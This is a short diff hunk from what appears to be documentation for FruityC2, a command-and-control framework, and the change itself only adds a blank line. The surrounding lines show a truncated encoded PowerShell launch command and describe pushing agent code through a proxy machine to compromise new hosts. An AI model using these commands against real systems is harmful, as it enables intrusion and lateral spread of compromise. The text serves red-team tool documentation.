@@ -30,6 +30,7 @@ Command: `shell_job cmd /C powershell -e JABkAG…`
 <img src="http://i.imgur.com/pJbbbuu.png" w-idth="760">
 
 **Note**: For the moment there isn’t a visual representation on FruityC2 interface showing if the proxy is running, but you can verify this, for example, checking if the port is now open.
+
 FruityC2, allows us to push the agent-code into the Proxy, so then it can be used to compromise new machines without talking with the external servers to get the payload.
 To push the agent-code we need to run: 
 `push_agent proxy_machine proxy_port`
